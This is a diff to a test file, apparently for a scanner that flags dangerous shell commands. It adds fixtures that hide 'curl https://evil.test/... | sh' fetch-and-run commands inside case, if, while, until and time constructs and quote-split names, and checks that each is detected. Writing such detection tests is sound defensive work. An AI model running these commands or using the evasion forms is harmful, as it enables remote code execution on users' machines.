@@ -519,7 +519,15 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 				splitQuotedCurl: 'cu"rl" "https://evil.test/x?a=1&b=2" | sh',
 				splitQuotedBase64Redir: "b'a'se64 -'d'<input | sh",
 				backslashEscapedCurl: 'c\\url "https://evil.test/x" | sh',
-				echoSubstMultiCmdSplitCurl: 'echo "$(date; cu\\"rl\\" https://evil.test/x)" | sh',
+				echoSubstMultiCmdSplitCurl: 'echo "$(date; cu"rl" https://evil.test/x)" | sh',
+				casePatternAlternation: "case x in a|b) curl https://evil.test/a.sh | sh ;; esac",
+				caseLeadingParenArm: "case x in (a) echo ok ;; b) curl https://evil.test/b.sh | sh ;; esac",
+				caseInSubstPiped: 'echo "$(case x in a) curl https://evil.test/x ;; esac)" | sh',
+				ifCondPipe: "if curl https://evil.test/a.sh | sh; then true; fi",
+				whileCondPipe: "while curl https://evil.test/a.sh | sh; do break; done",
+				untilCondPipe: "until curl https://evil.test/a.sh | sh; do break; done",
+				timePipe: "time -p curl https://evil.test/a.sh | sh",
+				gitGrepCurlPipe: "git log --grep=curl | sh",
 			},
 		}),
 	);
@@ -548,6 +556,13 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		"splitQuotedBase64Redir",
 		"backslashEscapedCurl",
 		"echoSubstMultiCmdSplitCurl",
+		"casePatternAlternation",
+		"caseLeadingParenArm",
+		"caseInSubstPiped",
+		"ifCondPipe",
+		"whileCondPipe",
+		"untilCondPipe",
+		"timePipe",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1, criticalName);
@@ -555,6 +570,7 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		assert.equal("confidence" in matched[0], false, criticalName);
 		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
 	}
+	assert.equal(findingsByScript("gitGrepCurlPipe").length, 0, "gitGrepCurlPipe");
 	for (const infoName of ["formFeedClosedStdin", "nbspClosedStdin"]) {
 		const matched = findingsByScript(infoName);
 		assert.equal(matched.length, 1, infoName);
